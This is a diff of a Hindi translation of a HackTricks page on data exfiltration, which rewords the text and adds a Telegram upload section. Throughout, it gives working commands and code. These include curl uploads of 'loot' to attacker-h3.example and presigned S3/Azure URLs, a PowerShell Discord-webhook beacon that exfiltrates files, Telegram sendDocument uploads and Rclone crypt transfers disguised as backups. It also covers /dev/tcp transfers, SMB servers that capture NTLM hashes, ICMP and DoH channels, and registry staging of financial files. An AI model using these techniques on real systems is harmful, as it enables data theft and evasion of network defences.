@@ -1,19 +1,19 @@
-# <span class="translation-source-anchor" id="exfiltration"></span>डेटा एक्सफ़िल्ट्रेशन
+# <span class="translation-source-anchor" id="exfiltration"></span>डेटा निष्कासन
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> `C:\Users\Public` में लूट को स्टेज करने और वैध बैकअप की नकल करने के लिए Rclone से उसे एक्सफ़िल्ट्रेट करने के एंड-टू-एंड उदाहरण के लिए, नीचे दिए गए वर्कफ़्लो की समीक्षा करें।
+>  `C:\Users\Public` में डेटा तैयार करने और वैध बैकअप का रूप देने के लिए Rclone से उसे बाहर भेजने का शुरू से अंत तक उदाहरण देखने के लिए, नीचे दिया गया कार्यप्रवाह देखें।
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>जानकारी एक्सफ़िल्ट्रेट करने के लिए आम तौर पर व्हाइटलिस्ट किए गए डोमेन
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>जानकारी बाहर भेजने के लिए आम तौर पर श्वेतसूची में शामिल डोमेन
 
-दुरुपयोग किए जा सकने वाले आम तौर पर व्हाइटलिस्ट किए गए डोमेन खोजने के लिए [https://lots-project.com/](https://lots-project.com/) देखें
+दुरुपयोग किए जा सकने वाले आम तौर पर श्वेतसूची में शामिल डोमेन खोजने के लिए [https://lots-project.com/](https://lots-project.com/) देखें
 
-## <span class="translation-source-anchor" id="copypaste-base64"></span>Base64 को कॉपी\&पेस्ट करना
+## <span class="translation-source-anchor" id="copypaste-base64"></span>कॉपी\&Base64 पेस्ट करें
 
 **Linux**
 
@@ -59,8 +59,8 @@ Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 
 ### <span class="translation-source-anchor" id="upload-files"></span>फ़ाइलें अपलोड करें
 
-- [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
-- [**SimpleHttpServer जो GET और POST अनुरोध प्रिंट करता है (हेडर भी)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
+- [**फाइल अपलोड वाले SimpleHttpServer**](https://gist.github.com/UniIsland/3346170)
+- [**GET और POST अनुरोध (साथ ही हेडर) प्रिंट करने वाला SimpleHttpServer**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
 - Python मॉड्यूल [uploadserver](https://pypi.org/project/uploadserver/):
 
 ```bash
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-यदि egress controls को क्लासिक **TCP/443** निरीक्षण के लिए ट्यून किया गया है, लेकिन **UDP/443** के मामले में वे उदार हैं, तो **HTTP/3** को बाध्य करने से ट्रांसफ़र TLS-over-TCP के बजाय **QUIC** पर जा सकता है। हमलावर के endpoint को native HTTP/3 समर्थन की आवश्यकता है (उदाहरण के लिए, ऐसा reverse proxy या upload endpoint जो पहले से `Alt-Svc: h3` का विज्ञापन कर रहा हो)।
+यदि एग्रेस नियंत्रणों को पारंपरिक **TCP/443** निरीक्षण के लिए समायोजित किया गया है, लेकिन **UDP/443** के मामले में वे ढीले हैं, तो **HTTP/3** को बाध्य करके स्थानांतरण को TLS-over-TCP के बजाय **QUIC** पर भेजा जा सकता है। हमलावर के एंडपॉइंट को नेटिव HTTP/3 समर्थन की आवश्यकता होती है (उदाहरण के लिए, ऐसा रिवर्स प्रॉक्सी या अपलोड एंडपॉइंट जो पहले से `Alt-Svc: h3` का विज्ञापन कर रहा हो)।
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-2025 के एक शोधपत्र (QUIC-Exfil) में पाया गया कि QUIC के एन्क्रिप्टेड हेडर और गतिशील पता परिवर्तन, TLS- या DNS-आधारित चैनलों की तुलना में फ़ायरवॉल-स्तर पर डेटा-चोरी का पता लगाना अधिक कठिन बना सकते हैं। इसमें सर्वर-पसंदीदा-पते की एक विधि भी प्रदर्शित की गई, जो डेटा-चोरी को सर्वर-साइड कनेक्शन माइग्रेशन के रूप में छिपाती है।<sup>[[9]](#references)</sup>
+2025 के एक शोधपत्र (QUIC-Exfil) में पाया गया कि QUIC के एन्क्रिप्ट किए गए हेडर और गतिशील पते में बदलाव के कारण, TLS- या DNS-आधारित चैनलों की तुलना में फ़ायरवॉल स्तर पर डेटा निष्कासन का पता लगाना कठिन हो सकता है, और इसमें सर्वर-पसंदीदा-पते वाली एक विधि प्रदर्शित की गई, जो डेटा निष्कासन को सर्वर-साइड कनेक्शन माइग्रेशन का रूप देती है।<sup>[[9]](#references)</sup>
 
-### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>पूर्व-हस्ताक्षरित / प्रत्यायोजित ऑब्जेक्ट-स्टोरेज अपलोड
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>पहले से हस्ताक्षरित / प्रत्यायोजित ऑब्जेक्ट-स्टोरेज अपलोड
 
-जब आप कम समय के लिए मान्य **हस्ताक्षरित URL** बना या प्राप्त कर सकते हैं, तो पीड़ित को केवल एक सामान्य HTTPS क्लाइंट की आवश्यकता होती है। इससे होस्ट पर क्लाउड SDK या लंबे समय तक मान्य क्रेडेंशियल इंस्टॉल करने की आवश्यकता नहीं रहती।<sup>[[8]](#references)</sup> इससे यह सामान्य ऑब्जेक्ट-स्टोरेज ट्रैफ़िक में भी घुल-मिल सकता है।
+जब आप कम अवधि वाला **हस्ताक्षरित URL** बना सकते हैं या प्राप्त कर सकते हैं, तो पीड़ित को केवल एक सामान्य HTTPS क्लाइंट की आवश्यकता होती है। इससे होस्ट पर क्लाउड SDK या लंबे समय तक चलने वाले क्रेडेंशियल इंस्टॉल करने की ज़रूरत नहीं पड़ती।<sup>[[8]](#references)</sup> इससे आम ऑब्जेक्ट-स्टोरेज ट्रैफ़िक में घुलना-मिलना भी संभव होता है।
 
-**Linux / macOS (AWS S3 पूर्व-हस्ताक्षरित `PUT`)**
+**Linux / macOS (AWS S3 पहले से हस्ताक्षरित `PUT`)**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (AWS S3 पूर्व-हस्ताक्षरित `PUT`)**
+**Windows PowerShell (AWS S3 पहले से हस्ताक्षरित `PUT`)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -157,7 +157,7 @@ Invoke-WebRequest -Method Put -InFile .\loot.7z `
   -Uri $presignedUrl
 ```
 
-**Azure Blob SAS URL**
+**Azure Blob के लिए SAS URL**
 
 ```bash
 curl -X PUT --data-binary @loot.7z \
@@ -166,15 +166,15 @@ curl -X PUT --data-binary @loot.7z \
   'https://acct.blob.core.windows.net/container/loot.7z?<sas>'
 ```
 
-नोट्स:
-- प्री-साइन्ड URLs / SAS टोकन आमतौर पर **पथ**, **HTTP विधि**, और **समाप्ति** को सीमित करते हैं।<sup>[[8]](#references)[[10]](#references)</sup>
-- Azure Blob `Put Blob` के लिए `x-ms-blob-type: BlockBlob` अनिवार्य है।<sup>[[10]](#references)</sup>
-- यह पैटर्न `curl`, `Invoke-WebRequest`, या किसी ऐसे कस्टम इम्प्लांट के साथ अच्छी तरह काम करता है जो रॉ HTTPS `PUT` अनुरोध जारी कर सके।
+Notes:
+- प्री-साइन किए गए URL / SAS टोकन आम तौर पर **पथ**, **HTTP विधि** और **समाप्ति** का दायरा तय करते हैं।<sup>[[8]](#references)[[10]](#references)</sup>
+- Azure Blob `Put Blob` के लिए, `x-ms-blob-type: BlockBlob` अनिवार्य है।<sup>[[10]](#references)</sup>
+- यह तरीका `curl`, `Invoke-WebRequest` या किसी भी ऐसे कस्टम इम्प्लांट के साथ अच्छी तरह काम करता है, जो कच्चा HTTPS `PUT` अनुरोध भेज सकता है।
 
 ### goshs
 
 [goshs](https://github.com/patrickhener/goshs), `python3 -m http.server` का एकल-बाइनरी विकल्प है।<sup>[[4]](#references)</sup>
-यह अपलोड, डाउनलोड, WebDAV, SFTP, SMB, TLS, प्रमाणीकरण, शेयर लिंक, और OOB सहयोग सुविधाओं (DNS, SMTP, NTLM हैश कैप्चर) का समर्थन करता है।<sup>[[4]](#references)</sup>
+यह अपलोड, डाउनलोड, WebDAV, SFTP, SMB, TLS, प्रमाणीकरण, शेयर लिंक और OOB सहयोग सुविधाओं (DNS, SMTP, NTLM हैश कैप्चर) का समर्थन करता है।<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>C2 और डेटा एक्सफ़िल्ट्रेशन के लिए Webhooks (Discord/Slack/Teams)
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>C2 और डेटा निष्कासन के लिए वेबहुक (Discord/Slack/Teams)
 
-Webhooks केवल-लेखन वाले HTTPS endpoints हैं, जो JSON और वैकल्पिक file parts स्वीकार करते हैं। इन्हें आम तौर पर विश्वसनीय SaaS domains के लिए अनुमति दी जाती है और इनके लिए OAuth/API keys की ज़रूरत नहीं होती, जिससे ये कम बाधा वाले beaconing और डेटा एक्सफ़िल्ट्रेशन के लिए उपयोगी बनते हैं।<sup>[[5]](#references)[[6]](#references)</sup>
+वेबहुक केवल-लिखने वाले HTTPS एंडपॉइंट होते हैं, जो JSON और वैकल्पिक फ़ाइल हिस्से स्वीकार करते हैं। इन्हें आम तौर पर विश्वसनीय SaaS डोमेन के लिए अनुमति मिली होती है और OAuth/API कुंजियों की आवश्यकता नहीं होती, इसलिए ये आसानी से बीकनिंग और डेटा निष्कासन के लिए उपयोगी हैं।<sup>[[5]](#references)[[6]](#references)</sup>
 
 मुख्य विचार:
-- Endpoint: Discord https://discord.com/api/webhooks/<id>/<token> का उपयोग करता है
-- payload_json नाम वाला part, जिसमें {"content":"..."} हो, और वैकल्पिक file नाम वाले file part(s) के साथ POST multipart/form-data करें।
-- Operator loop का पैटर्न: आवधिक beacon -> directory recon -> लक्षित file exfil -> recon dump -> sleep. HTTP 204 NoContent/200 OK डिलीवरी की पुष्टि करते हैं।
+- एंडपॉइंट: Discord में https://discord.com/api/webhooks/<id>/<token> का उपयोग होता है
+- ऐसे POST multipart/form-data अनुरोध भेजें, जिसमें payload_json नाम का एक भाग हो और उसमें {"content":"..."} हो; साथ ही file नाम वाले वैकल्पिक फ़ाइल भाग भी हो सकते हैं।
+- ऑपरेटर लूप का पैटर्न: आवधिक बीकन -> डायरेक्टरी टोही -> लक्षित फ़ाइल निष्कासन -> टोही डंप -> प्रतीक्षा। HTTP 204 NoContent/200 OK डिलीवरी की पुष्टि करते हैं।
 
-PowerShell PoC (Discord):
+PowerShell अवधारणा का प्रमाण (Discord):
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -284,32 +284,44 @@ while ($true) {
 }
 ```
 
-नोट्स:
-- इसी तरह के पैटर्न अन्य collaboration platforms (Slack/Teams) पर भी लागू होते हैं, जो उनके incoming webhooks का उपयोग करते हैं; URL और JSON schema को तदनुसार समायोजित करें।
-- Discord Desktop cache artifacts और webhook/API recovery की DFIR के लिए, नीचे दिया गया संबंधित पेज देखें।<sup>[[7]](#references)</sup>
+Notes:
+- इसी तरह के तरीके अन्य सहयोग प्लेटफ़ॉर्म (Slack/Teams) पर भी लागू होते हैं; उनके इनकमिंग वेबहुक का उपयोग करें और URL तथा JSON स्कीमा को तदनुसार समायोजित करें।
+- Discord Desktop कैश आर्टिफैक्ट और वेबहुक/API रिकवरी की DFIR जाँच के लिए, नीचे दिया गया संबंधित पृष्ठ देखें।<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>वापसी चैनल के रूप में Registry artifacts
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Telegram Bot API फ़ाइल अपलोड
 
-जब code पहले से किसी build या documentation worker में execute होता है और किसी package registry से authenticate कर सकता है, तो registry स्वयं एक वापसी चैनल हो सकती है। GemStuffer के उदाहरणों में, एक payload ने प्राप्त response files के साथ **एक नया gem** बनाया और उसे RubyGems के `/api/v1/gems` के ज़रिए push करने का प्रयास किया; दूसरे ने प्राप्त response को `README.md` में लिखा, उसका `.yardopts` loader हटाया और **उसी gem का नया version** प्रकाशित करने का प्रयास किया। यह installation-time hook से अलग है और इसके लिए एक मान्य publishing credential तथा outbound registry access आवश्यक है।<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+स्टेज की गई फ़ाइलों को आर्काइव करके, Bot API की `sendDocument` विधि के माध्यम से HTTPS पर Telegram चैट में भेजा जा सकता है। उल्लिखित मामले में, इस चैनल का उपयोग आर्काइव निष्कासन के लिए किया गया था।<sup>[[16]](#references)[[17]](#references)</sup>
 
-एक दूसरे variant ने registry के **webhook configuration का उपयोग storage के रूप में किया**, न कि outbound callback के रूप में। इसने response को zlib से compress किया, उसे URL-safe Base64 में encode किया, padding हटाई और उसे अधिकतम 220 characters वाले क्रमांकित URL segments में बाँटा। Webhooks प्रबंधित करने की अनुमति वाली key के साथ, `POST /api/v1/web_hooks` में `gem_name` और `url` स्वीकार किए जाते हैं; `GET /api/v1/web_hooks.json` उस account के लिए सहेजे गए URLs की सूची देता है। क्रमांकित segments और एक end marker से किसी अधिकृत reader को data फिर से बनाने में मदद मिलती है। उदाहरण में `example.com` host, सहेजी गई value के भीतर केवल एक placeholder था; यह किसी काम कर रहे C2 endpoint या सफल delivery का प्रमाण नहीं था।<sup>[[13]](#references)[[14]](#references)</sup>
+भेजने वाले को एक वैध बॉट टोकन और एक ऐसा गंतव्य चैट चाहिए जहाँ बॉट पोस्ट कर सके। चैट को `chat_id` के रूप में और स्थानीय आर्काइव को multipart/form-data के `document` फ़ील्ड के रूप में दें। होस्ट किया गया API फ़िलहाल दस्तावेज़ों को 50 MB तक सीमित करता है; सफलता और API त्रुटि में अंतर करने के लिए JSON के `ok` फ़ील्ड की जाँच करें।<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>वापसी चैनल के रूप में रजिस्ट्री आर्टिफ़ैक्ट
+
+जब कोड पहले से किसी बिल्ड या दस्तावेज़ीकरण वर्कर में चल रहा हो और पैकेज रजिस्ट्री से प्रमाणित हो सकता हो, तो रजिस्ट्री स्वयं एक वापसी चैनल बन सकती है। GemStuffer के उदाहरणों में, एक पेलोड ने प्राप्त प्रतिक्रिया फ़ाइलों के साथ **एक नया gem** बनाया और उसे RubyGems के `/api/v1/gems` के ज़रिए पुश करने का प्रयास किया; दूसरे ने प्राप्त प्रतिक्रिया को `README.md` में लिखा, उसका `.yardopts` लोडर हटाया, और **उसी gem का नया संस्करण** प्रकाशित करने का प्रयास किया। यह इंस्टॉलेशन के समय चलने वाले हुक से अलग है और इसके लिए एक मान्य प्रकाशन क्रेडेंशियल तथा बाहरी रजिस्ट्री तक पहुँच आवश्यक है।<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+
+दूसरे संस्करण में रजिस्ट्री के **वेबहुक कॉन्फ़िगरेशन को संग्रहण के रूप में इस्तेमाल किया गया**, न कि बाहरी कॉलबैक के रूप में। इसने zlib से एक रिस्पॉन्स को संपीड़ित किया, उसे URL-सुरक्षित Base64 में एनकोड किया, पैडिंग हटाई और उसे अधिकतम 220 वर्णों वाले क्रमांकित URL खंडों में बाँट दिया। वेबहुक प्रबंधित करने की अनुमति वाली कुंजी के साथ, `POST /api/v1/web_hooks` `gem_name` और `url` स्वीकार करता है; `GET /api/v1/web_hooks.json` उस खाते के लिए सहेजे गए URL की सूची देता है। क्रमांकित खंड और एक अंतिम मार्कर किसी अधिकृत पाठक को डेटा फिर से जोड़ने देते हैं। उदाहरण में `example.com` होस्ट, सहेजी गई वैल्यू में केवल एक प्लेसहोल्डर था; यह किसी काम कर रहे C2 एंडपॉइंट या सफल डिलीवरी का प्रमाण नहीं था।<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-प्रारंभिक [YARD `.yardopts` निष्पादन पथ](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) के लिए, रजिस्ट्री चैनल केवल निष्पादन के बाद की एक संभावना है। सफल `POST` या बाद में पढ़े जा सकने वाले artifact को अलग से देखा जाना चाहिए; उद्धृत नमूने मुख्यतः प्रकाशन और पंजीकरण के प्रयास दिखाते हैं।<sup>[[12]](#references)[[13]](#references)</sup>
+शुरुआती [YARD `.yardopts` निष्पादन पथ](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) के लिए, रजिस्ट्री चैनल केवल निष्पादन के बाद की एक संभावना है। सफल `POST` या बाद में पढ़ा जा सकने वाला आर्टिफैक्ट अलग से देखा जाना चाहिए; उद्धृत नमूने मुख्यतः प्रकाशन और पंजीकरण के प्रयास दिखाते हैं।<sup>[[12]](#references)[[13]](#references)</sup>
 
-## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>स्टेजिंग और वापसी के लिए Windows Registry मान
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>स्टेजिंग और वापसी के लिए Windows Registry वैल्यू
 
-Windows होस्ट पर कोड निष्पादन और HKLM कुंजी में लिखने की अनुमति होने पर, फ़ाइलों की सामग्री को अलग-अलग फ़ाइलों के बजाय `REG_SZ` मानों में स्टेज किया जा सकता है। रिपोर्ट किए गए वर्कफ़्लो में, PowerShell ने एक्सटेंशन और आकार के आधार पर अधिकतम 40 फ़ाइलें चुनीं, उन्हें Base64-एन्कोड किया, और प्रत्येक मूल पथ तथा एन्कोड की गई सामग्री को `HKLM:\SOFTWARE` के अंतर्गत क्रमांकित मान में संग्रहीत किया। इसने एक गणना मान भी लिखा। यह **स्थानीय स्टेजिंग** है, स्वयं रजिस्ट्री के ज़रिए डेटा निकालना नहीं; रिपोर्ट में अलग SMB प्रतियों और HTTP अपलोड का वर्णन है।<sup>[[15]](#references)</sup>
+Windows होस्ट पर कोड निष्पादन और HKLM कुंजी में लिखने की अनुमति होने पर, फ़ाइलों की सामग्री अलग फ़ाइलों के बजाय `REG_SZ` वैल्यू में स्टेज की जा सकती है। रिपोर्ट किए गए वर्कफ़्लो में, PowerShell ने एक्सटेंशन और आकार के आधार पर अधिकतम 40 फ़ाइलें चुनीं, उन्हें Base64 में एनकोड किया और हर फ़ाइल का मूल पथ तथा एनकोड की गई सामग्री, `HKLM:\SOFTWARE` के अंतर्गत एक क्रमांकित वैल्यू में रखी। इसने एक गणना वैल्यू भी लिखी। यह **स्थानीय स्टेजिंग** है, रजिस्ट्री द्वारा स्वयं डेटा बाहर भेजना नहीं; रिपोर्ट में अलग SMB कॉपियाँ और एक HTTP अपलोड बताया गया है।<sup>[[15]](#references)</sup>
 
-इसी रिपोर्ट में DCOM/CIM के ज़रिए चलाए गए और `HKLM\SOFTWARE\VC31` से परिणाम लौटाने के लिए Remote Registry का उपयोग करने वाले एक अलग बैकअप-क्रेडेंशियल प्रयास का भी वर्णन है। उसका परिणाम अज्ञात था। नीचे दिया गया संक्षिप्त उदाहरण वित्तीय फ़ाइलों के स्टेजिंग पैटर्न को दर्शाता है, न कि उससे पहले वाले परिणाम-वापसी पथ को।<sup>[[15]](#references)</sup>
+इसी रिपोर्ट में बैकअप क्रेडेंशियल हासिल करने का एक अलग प्रयास भी बताया गया है, जो DCOM/CIM के ज़रिए चला और परिणाम लौटाने के लिए Remote Registry का इस्तेमाल करके `HKLM\SOFTWARE\VC31` से डेटा वापस लाया। इसका नतीजा अज्ञात था। नीचे दिया गया संक्षिप्त उदाहरण वित्तीय फ़ाइलों की स्टेजिंग का तरीका दिखाता है, न कि पहले बताए गए वापसी पथ को।<sup>[[15]](#references)</sup>
 
 ```powershell
 $files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
@@ -327,15 +339,15 @@ foreach ($f in $files) {
 New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
 ```
 
-मानों के नाम मनमाने होते हैं। इस पैटर्न में, encoded-size जाँच से **पहले** काउंटर बढ़ता है। रिपोर्ट की गई स्क्रिप्ट ने write errors को भी दबा दिया था। इसलिए `FINCOUNT` उन फ़ाइलों को दर्ज करता है जिन पर विचार किया गया, न कि ज़रूरी तौर पर उन मानों को जिन्हें लिखा गया; जाँचें कि वास्तव में कौन-से मान मौजूद हैं।<sup>[[15]](#references)</sup> किसी दूसरे return path के लिए, [Impacket WMI आउटपुट पुनर्प्राप्ति](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval) देखें।
+वैल्यू के नाम मनमाने होते हैं। इस तरीके में, एनकोड किए गए आकार की जाँच से **पहले** काउंटर बढ़ता है। रिपोर्ट की गई स्क्रिप्ट ने लिखने की त्रुटियों को भी दबा दिया। इसलिए `FINCOUNT` उन फ़ाइलों की संख्या दर्ज करता है जिन पर विचार किया गया, ज़रूरी नहीं कि लिखी गई वैल्यू की; जाँचें कि वास्तव में कौन-सी वैल्यू मौजूद हैं।<sup>[[15]](#references)</sup> अलग वापसी पथ के लिए, [Impacket WMI आउटपुट पुनर्प्राप्ति](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval) देखें।
 
-## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (क्लाउड/ऑब्जेक्ट-स्टोरेज डेटा निष्कासन)
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (क्लाउड/ऑब्जेक्ट-स्टोरेज के ज़रिए डेटा बाहर भेजना)
 
-आधुनिक ऑपरेटर अक्सर **चुराए गए डेटा को स्थानीय रूप से स्टेज करते हैं** और फिर [Rclone](https://rclone.org/) का उपयोग करते हैं, ताकि ट्रांसफ़र सामान्य बैकअप या सिंक जॉब जैसा लगे। एक व्यावहारिक पैटर्न यह है:
+आधुनिक ऑपरेटर अक्सर **चुराए गए डेटा को स्थानीय रूप से स्टेज करते हैं** और फिर ट्रांसफ़र को सामान्य बैकअप या सिंक जॉब जैसा दिखाने के लिए [Rclone](https://rclone.org/) का इस्तेमाल करते हैं। एक व्यावहारिक तरीका है:
 
 1. एक सामान्य रिमोट (`s3`, `webdav`, `drive`, `mega`, ...)
-2. एक `crypt` रैपर, ताकि **कंटेंट और फ़ाइलनाम क्लाइंट-साइड पर एन्क्रिप्ट हों**
-3. यदि प्रोवाइडर ऑब्जेक्ट-साइज़ की सीमाएँ लागू करता है या आप अपलोड की छोटी इकाइयाँ चाहते हैं, तो एक वैकल्पिक `chunker` रैपर
+2. एक `crypt` रैपर, ताकि **सामग्री और फ़ाइलनाम क्लाइंट-साइड पर एन्क्रिप्ट हों**
+3. एक वैकल्पिक `chunker` रैपर, यदि प्रदाता ऑब्जेक्ट के आकार की सीमा लागू करता हो या आप अपलोड की छोटी इकाइयाँ चाहते हों
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -353,11 +365,11 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 # If you created the chunker wrapper, upload to overlay:... instead
 ```
 
-नोट्स:
-- `crypt` फ़ाइलों की सामग्री और नाम, दोनों को एन्क्रिप्ट कर सकता है।<sup>[[3]](#references)</sup>
-- `chunker` बड़ी फ़ाइलों को पारदर्शी रूप से विभाजित करता है और डाउनलोड के समय उन्हें फिर से जोड़ता है।<sup>[[11]](#references)</sup>
-- `rclone.conf` में `crypt` सीक्रेट **छिपे हुए** रूप में संग्रहीत होते हैं; यह संग्रहीत डेटा की मज़बूत सुरक्षा नहीं है।<sup>[[3]](#references)</sup> अल्पकालिक कार्रवाइयों के लिए, एक समर्पित अस्थायी कॉन्फ़िगरेशन को प्राथमिकता दें और बाद में उसे हटा दें। यदि आपको इसे अधिक समय तक रखना ही है, तो डिस्क पर एक सादा `rclone.conf` छोड़ने के बजाय एन्क्रिप्टेड कॉन्फ़िगरेशन हैंडलिंग (`RCLONE_CONFIG_PASS` / `--password-command`) को प्राथमिकता दें।<sup>[[11]](#references)</sup>
-- यदि लक्ष्य पहले से **OneDrive**, **Google Drive**, या **Dropbox** के साथ सिंक होता है, तो लूट को सिंक्रनाइज़ की गई डायरेक्टरी में कॉपी करने से नया ट्रांसफ़र बाइनरी डालने के बजाय पहले से स्वीकृत क्लाइंट का लाभ लिया जा सकता है।
+Notes:
+- `crypt` फ़ाइलों की सामग्री और नाम, दोनों एन्क्रिप्ट कर सकता है।<sup>[[3]](#references)</sup>
+- `chunker` बड़ी फ़ाइलों को पारदर्शी ढंग से विभाजित करता है और डाउनलोड के समय उन्हें फिर से जोड़ता है।<sup>[[11]](#references)</sup>
+- `rclone.conf`, `crypt` सीक्रेट को **छिपाए हुए** रूप में रखता है; यह आराम की स्थिति में मज़बूत सुरक्षा नहीं है।<sup>[[3]](#references)</sup> कम समय के ऑपरेशनों के लिए, एक समर्पित अस्थायी कॉन्फ़िगरेशन का उपयोग करें और बाद में उसे हटा दें। यदि आपको इसे अधिक समय तक रखना ही पड़े, तो डिस्क पर बिना सुरक्षा वाली `rclone.conf` फ़ाइल छोड़ने के बजाय एन्क्रिप्टेड कॉन्फ़िगरेशन प्रबंधन (`RCLONE_CONFIG_PASS` / `--password-command`) को प्राथमिकता दें।<sup>[[11]](#references)</sup>
+- यदि लक्ष्य पहले से **OneDrive**, **Google Drive** या **Dropbox** के साथ सिंक करता है, तो सिंक की गई डायरेक्टरी में डेटा की प्रतिलिपि डालने से नया ट्रांसफ़र बाइनरी डालने के बजाय पहले से स्वीकृत क्लाइंट का लाभ उठाया जा सकता है।
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -365,7 +377,7 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 
 ## FTP
 
-### <span class="translation-source-anchor" id="ftp-server-python"></span>FTP सर्वर (Python)
+### <span class="translation-source-anchor" id="ftp-server-python"></span>FTP सर्वर (python)
 
 ```bash
 pip3 install pyftpdlib
@@ -423,7 +435,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-या **samba का उपयोग करके** SMB share बनाएँ:
+या **samba का उपयोग करके** SMB शेयर बनाएँ:
 
 ```bash
 apt-get install samba
@@ -440,7 +452,7 @@ chmod 777 /tmp/smb
 service smbd restart
 ```
 
-Windows
+विंडोज़
 
 ```bash
 CMD-Wind> \\10.10.14.14\path\to\exe
@@ -451,7 +463,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) एकल-बाइनरी विकल्प है, जो SMB पर फ़ाइलें उपलब्ध कराता है और कनेक्ट होने वाले क्लाइंट्स से NTLM हैश कैप्चर करता है।<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) एक सिंगल-बाइनरी विकल्प है, जो SMB पर फ़ाइलें उपलब्ध कराता है और कनेक्ट होने वाले क्लाइंट से NTLM हैश कैप्चर करता है।<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -471,7 +483,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-यदि पीड़ित के पास SSH है, तो हमलावर पीड़ित की कोई डायरेक्टरी अपने सिस्टम पर माउंट कर सकता है।
+यदि पीड़ित के पास SSH है, तो हमलावर पीड़ित की डायरेक्टरी को अपने सिस्टम पर माउंट कर सकता है।
 
 ```bash
 sudo apt-get install sshfs
@@ -504,7 +516,7 @@ exec 6< /dev/tcp/10.10.10.10/4444
 cat <&6 > file.txt
 ```
 
-**@BinaryShadow\_** का धन्यवाद
+**@BinaryShadow\_** के सौजन्य से
 
 ## **ICMP**
 
@@ -528,7 +540,7 @@ sniff(iface="tun0", prn=process_packet)
 
 ## <span class="translation-source-anchor" id="dns-over-https-doh"></span>HTTPS पर DNS (DoH)
 
-अगर क्लासिक UDP/53 DNS में बहुत शोर होता है या उसे ब्लॉक किया गया है, लेकिन आउटबाउंड HTTPS को व्यापक रूप से अनुमति है, तो DNS-लेबल एक्सफ़िल्ट्रेशन के सामान्य पैटर्न को किसी सार्वजनिक रिज़ॉल्वर को भेजे जाने वाले **DoH** अनुरोधों के भीतर लपेटा जा सकता है। हर लेबल को DNS की 63-बाइट सीमा से काफी कम रखें और Base32 जैसे DNS-सुरक्षित वर्णमाला का इस्तेमाल करें।
